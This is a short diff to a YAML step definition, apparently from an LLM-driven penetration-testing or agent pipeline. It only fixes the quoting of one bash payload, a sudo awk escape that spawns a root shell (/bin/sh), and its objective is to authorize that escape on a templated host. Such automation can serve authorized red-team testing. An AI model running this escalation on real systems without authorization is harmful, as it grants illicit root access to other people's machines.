@@ -18,7 +18,7 @@ steps:
   - tool: bash
     params:
       handoff: planner
-      payload: 'awk sudo escape: sudo awk '\''BEGIN {system("/bin/sh")}'\'''
+      payload: "awk sudo escape: sudo awk 'BEGIN {system(\"/bin/sh\")}'"
       inverse: 'exit shell'
       objective: 'Authorize awk sudo escape on {host}.'
     needs_llm: true
